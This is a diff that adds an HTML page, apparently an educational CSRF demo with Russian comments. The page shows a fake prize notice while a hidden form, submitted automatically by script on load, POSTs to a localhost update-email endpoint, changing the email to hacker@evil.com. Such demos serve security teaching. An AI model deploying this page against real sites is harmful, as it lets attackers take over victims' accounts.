@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+  <meta charset="UTF-8">
+  <title>Вы выиграли приз! 🎉</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: #fff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      min-height: 100vh;
+      margin: 0;
+    }
+    .box {
+      text-align: center;
+      padding: 40px;
+      border: 2px solid #ddd;
+      border-radius: 12px;
+      max-width: 400px;
+    }
+    h1 { color: #333; margin-bottom: 16px; }
+    p  { color: #666; line-height: 1.6; }
+  </style>
+</head>
+<body>
+
+  <!--
+    ⚠️ УЧЕБНАЯ ДЕМОНСТРАЦИЯ CSRF-АТАКИ
+    Эта страница имитирует "невинный" сайт, который на самом деле
+    скрытно отправляет POST-запрос на http://localhost:3000/update-email.
+
+    Жертва видит безобидный контент, пока в фоне отправляется форма.
+    Браузер автоматически прикрепляет cookie сессии → сервер доверяет запросу.
+  -->
+
+  <div class="box">
+    <h1>🎉 Поздравляем!</h1>
+    <p>Вы выиграли бесплатную подписку.<br>Идёт активация...</p>
+  </div>
+
+  <!-- Скрытая вредоносная форма -->
+  <form id="evil-form"
+        action="http://localhost:3000/update-email"
+        method="POST"
+        style="display:none">
+    <input type="hidden" name="email" value="hacker@evil.com">
+  </form>
+
+  <script>
+    // Автоматически отправляет форму при открытии страницы
+    document.getElementById('evil-form').submit();
+  </script>
+
+</body>
+</html>
